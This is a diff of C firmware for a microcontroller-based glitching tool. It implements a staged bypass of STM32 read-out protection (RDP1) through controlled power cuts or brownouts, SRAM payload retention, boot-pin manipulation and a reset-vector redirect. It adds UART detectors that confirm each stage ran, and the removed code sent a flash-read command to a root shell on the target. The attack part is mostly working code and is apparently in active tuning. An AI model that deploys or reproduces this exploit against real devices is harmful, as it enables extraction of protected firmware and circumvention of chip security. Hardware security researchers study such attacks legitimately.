@@ -3051,29 +3051,56 @@ void target_power_bypass(uint32_t max_attempts, uint32_t dump_bytes, uint32_t gl
         gr.nrst_went_low = false;
         gr.thresh_reached = true;
 
-        // F1-style ADC-gated brownout (identical to target_power_payload): dip the
-        // rail only to the sweep threshold — shallow, above the ~1.77V SRAM-retention
-        // floor so the uploaded payload survives — to trip BOR/POR, hold ~50us for the
-        // reset latch, then restore. A deep/fixed full kill (the old 2ms kill) collapses
-        // VDD past retention and WIPES the SRAM payload before stage1 can run. Same
-        // brownout the STM32F1 bypass uses.
-        uint64_t t0 = time_us_64();
-        gpio_clr_mask(1u << POWER_PIN1);
-        while (true) {
-            uint16_t val = adc_read();
-            if (val < gr.vmin_raw) gr.vmin_raw = val;
-            if (val <= thresh) break;
-            if (time_us_64() - t0 > 500000) { gr.thresh_reached = false; break; }
+        // INVESTIGATION: full-cut (VDD->0, clears the condition-1 debug lock) vs the
+        // F1-style ADC brownout (shallow, retains SRAM but may NOT clear the lock).
+        // glitch_mv in [1,999] => full cut of glitch_mv microseconds; else brownout.
+        bool fullcut = (glitch_mv >= 1 && glitch_mv <= 999);
+        if (fullcut) {
+            // Hi-Z BOOT0/1 + UART TX (the rail's driven back-feeders) so VDD can
+            // actually collapse to ~0 (a true power-on reset, the only thing that
+            // clears the SWD-set debug lock); sink the power pins; hold; then restore
+            // BOOT0/1 HIGH (so it re-boots from SRAM) and power. Brief => VCAP/SRAM
+            // retention keeps the uploaded payload alive across the cut.
+            gpio_set_dir(BOOT0_PIN, GPIO_IN);
+            gpio_set_dir(BOOT1_PIN, GPIO_IN);
+            gpio_set_dir(TARGET_UART_TX_PIN, GPIO_IN);
+            gpio_set_dir(POWER_PIN1, GPIO_OUT);
+            gpio_set_dir(POWER_PIN2, GPIO_OUT);
+            gpio_set_dir(POWER_PIN3, GPIO_OUT);
+            gpio_clr_mask(POWER_MASK);
+            uint64_t t0 = time_us_64();
+            uint16_t vlo = 4095;
+            while (time_us_64() - t0 < glitch_mv) {
+                uint16_t v = adc_read(); if (v < vlo) vlo = v;
+            }
+            gr.vmin_raw = vlo;
+            gpio_set_dir(BOOT0_PIN, GPIO_OUT); gpio_put(BOOT0_PIN, 1);
+            gpio_set_dir(BOOT1_PIN, GPIO_OUT); gpio_put(BOOT1_PIN, 1);
+            gpio_set_dir(TARGET_UART_TX_PIN, GPIO_OUT); gpio_put(TARGET_UART_TX_PIN, 1);
+            gpio_set_mask(POWER_MASK);
+            gr.glitch_us = (uint32_t)(time_us_64() - t0);
+            gr.nrst_went_low = true;   // a full VDD cut always PORs
+        } else {
+            // F1-style ADC-gated brownout: dip only to the sweep threshold (shallow,
+            // above the ~1.77V SRAM-retention floor) to trip BOR/POR, hold, restore.
+            uint64_t t0 = time_us_64();
+            gpio_clr_mask(1u << POWER_PIN1);
+            while (true) {
+                uint16_t val = adc_read();
+                if (val < gr.vmin_raw) gr.vmin_raw = val;
+                if (val <= thresh) break;
+                if (time_us_64() - t0 > 500000) { gr.thresh_reached = false; break; }
+            }
+            if (gr.thresh_reached) {
+                sleep_us(50);
+                uint16_t val = adc_read();
+                if (val < gr.vmin_raw) gr.vmin_raw = val;
+            }
+            gpio_set_dir(POWER_PIN2, GPIO_OUT);
+            gpio_set_dir(POWER_PIN3, GPIO_OUT);
+            gpio_set_mask(POWER_MASK);
+            gr.glitch_us = (uint32_t)(time_us_64() - t0);
         }
-        if (gr.thresh_reached) {
-            sleep_us(50);
-            uint16_t val = adc_read();
-            if (val < gr.vmin_raw) gr.vmin_raw = val;
-        }
-        gpio_set_dir(POWER_PIN2, GPIO_OUT);
-        gpio_set_dir(POWER_PIN3, GPIO_OUT);
-        gpio_set_mask(POWER_MASK);
-        gr.glitch_us = (uint32_t)(time_us_64() - t0);
 
         for (int i = 0; i < 5000; i++) {
             if (!gpio_get(reset_pin)) { gr.nrst_went_low = true; break; }
@@ -3116,6 +3143,27 @@ void target_power_bypass(uint32_t max_attempts, uint32_t dump_bytes, uint32_t gl
     // Init UART1 for RX at 115200 baud (matches payload USART1 config)
     target_uart_listen_raw();
 
+    // === STAGE-1 DETECTOR: scan for the "S1" marker before the stage-2 reset ===
+    // Proves in-band (no SWD) that stage 1 ran AND that the SRAM payload survived the
+    // launch — essential when tuning the stage-1 reset (POR vs brownout, depth/width).
+    {
+        uart_hw_t *d1 = uart_get_hw(TARGET_UART_ID);
+        while (!(d1->fr & (1u << 4))) (void)d1->dr;      // drain stale
+        uint8_t s1st = 0; bool s1 = false; uint32_t s1b = 0;
+        uint64_t t1 = time_us_64() + 1200000;
+        while (time_us_64() < t1) {
+            if (!(d1->fr & (1u << 4))) {
+                uint8_t c = (uint8_t)(d1->dr & 0xFF); s1b++;
+                if (s1st == 0 && c == 'S') s1st = 1;
+                else if (s1st == 1 && c == '1') { s1 = true; break; }
+                else s1st = (c == 'S') ? 1 : 0;
+            }
+        }
+        uart_cli_printf("STAGE1-DETECT: uart_bytes=%lu marker=%s => stage1 %s\r\n",
+                        (unsigned long)s1b, s1 ? "S1" : "none",
+                        s1 ? "RAN" : "did-NOT-run");
+    }
+
     // === Step 5: Flash-boot + warm nRST — FPB remaps the reset vector to stage 2 ===
     uart_cli_send("[5] BOOT0=0 + warm nRST pulse to launch stage2 (FPB preserved -> redirect)...\r\n");
     gpio_put(BOOT0_PIN, 0);
@@ -3149,57 +3197,49 @@ void target_power_bypass(uint32_t max_attempts, uint32_t dump_bytes, uint32_t gl
     #define BYPASS_TIMEOUT_US 5000000  // 5 second total timeout
     #define BYPASS_BYTE_TIMEOUT_US 500000  // 500ms idle = give up
 
-    // TEMP: NO re-init, NO settle — poll GP5 FR immediately & continuously for 4s
-    // (stage2's flood is brief and happens right after nRST release).
+    // === STAGE-2 DETECTOR (fast, deterministic, in-band — NO SWD) ===
+    // In-band proof that stage 2 ran at RDP1 (SWD would re-latch the debug domain).
+    // 1.5s UART scan for the "RDP1" marker @115200, then 1.5s raw GP5 edge count.
+    // A found marker OR continuous edges == target is transmitting == stage 2 RAN.
     {
-        // PASSIVE 6s: touch NOTHING on the target (no UART reads, no GPIO) so we
-        // can tell (on the FTDI) whether the target flood is stopped BY THE PICO
-        // or dies on its own. Then drain whatever the FIFO holds.
-        uart_cli_printf("[PASSIVE] 6s idle (no pico activity on target)...\r\n");
-        sleep_ms(1500);
-
-        // === Talk to the lolwheel rootshell: 256000 8N1, send a flash-read, capture ===
-        {
-            uart_mux_set_line(UART_OWNER_TARGET, 256000, 8, UART_PARITY_NONE, 1);
-            uart_set_irq_enables(TARGET_UART_ID, false, false);
-            uart_hw_t *h2 = uart_get_hw(TARGET_UART_ID);
-            while (!(h2->fr & (1u<<4))) (void)h2->dr;  // drain greeting leftovers
-            const char *cmd = "R 08000000 00000010\r";
-            for (const char *p=cmd; *p; p++) { while (h2->fr & (1u<<5)); h2->dr = *p; }
-            uart_cli_send("[SHELL] sent 'R 08000000 00000010' @256000; reply:\r\n    ");
-            uint32_t got=0, col=0; uint64_t te=time_us_64()+3000000;
-            while (time_us_64()<te) {
-                if (!(h2->fr & (1u<<4))) {
-                    uint8_t c=(uint8_t)(h2->dr&0xFF);
-                    uart_cli_printf("%02X ", c);
-                    if (++col%16==0) uart_cli_send("\r\n    ");
-                    got++;
-                }
+        uart_hw_t *d = uart_get_hw(TARGET_UART_ID);
+        while (!(d->fr & (1u << 4))) (void)d->dr;         // drain stale RX
+        static const char mk[4] = { 'R','D','P','1' };
+        uint8_t st = 0; bool marker = false; uint32_t ubytes = 0;
+        uint64_t te = time_us_64() + 1500000;
+        while (time_us_64() < te) {
+            if (!(d->fr & (1u << 4))) {
+                uint8_t c = (uint8_t)(d->dr & 0xFF); ubytes++;
+                if (c == (uint8_t)mk[st]) { if (++st == 4) { marker = true; break; } }
+                else st = (c == 'R') ? 1 : 0;
             }
-            uart_cli_printf("\r\n[SHELL] reply %lu bytes\r\n", (unsigned long)got);
-            target_uart_init(4,5,115200);
         }
-        uart_hw_t *dhw = uart_get_hw(TARGET_UART_ID);
-        uint32_t n=0,col=0;
-        while (!(dhw->fr & (1u<<4)) && n<256) { uint8_t c=(uint8_t)(dhw->dr&0xFF);
-            if(n<32) uart_cli_printf("%02X ",c); n++; }
-        uart_cli_printf("\r\n[PASSIVE] FIFO drained %lu bytes after 6s\r\n",(unsigned long)n);
-
-        // GPIO-input probe on GP5: bypass UART, count edges on the raw pin.
+        if (marker) {
+            // Stage 2 ran. Restored 4/4-era detector: the V-SP marker payload
+            // (rdp_bypass_fpbtest.S) loops "RDP1" forever, so just report the
+            // verdict. (The dump-capture that read CPUID + a flash stream here was
+            // added for the fpbdump payload and would misread the RDP1 loop as a
+            // bogus dump — removed to match the 4/4 confirmed-launch firmware.)
+            uart_cli_printf("STAGE2-DETECT: gp5_edges=0 uart_bytes=%lu marker=RDP1 => stage2 RAN\r\n",
+                            (unsigned long)ubytes);
+            target_uart_init(4, 5, 115200);
+            goto bypass_cleanup;
+        }
+        // marker not found: raw-edge fallback (stage1 S1 would also make edges, so
+        // only the distinct RDP1 marker above proves stage 2).
         gpio_init(TARGET_UART_RX_PIN);
         gpio_set_dir(TARGET_UART_RX_PIN, GPIO_IN);
         gpio_pull_up(TARGET_UART_RX_PIN);
-        int last = gpio_get(TARGET_UART_RX_PIN); uint32_t edges=0, samples=0;
-        uint64_t te2 = time_us_64()+2000000;
-        while (time_us_64()<te2) {
+        int last = gpio_get(TARGET_UART_RX_PIN); uint32_t edges = 0;
+        uint64_t te2 = time_us_64() + 1500000;
+        while (time_us_64() < te2) {
             int v = gpio_get(TARGET_UART_RX_PIN);
             if (v != last) { edges++; last = v; }
-            samples++;
         }
-        uart_cli_printf("[GP5] raw-pin edges in 2s: %lu (samples %lu), level now %d\r\n",
-                        (unsigned long)edges,(unsigned long)samples, gpio_get(TARGET_UART_RX_PIN));
-        // restore UART
-        target_uart_init(4,5,115200);
+        target_uart_init(4, 5, 115200);
+        uart_cli_printf("STAGE2-DETECT: gp5_edges=%lu uart_bytes=%lu marker=none => stage2 did-NOT-run\r\n",
+                        (unsigned long)edges, (unsigned long)ubytes);
+        goto bypass_cleanup;
     }
 
     // --- Wait for "RDP1" header (scan byte-by-byte) ---
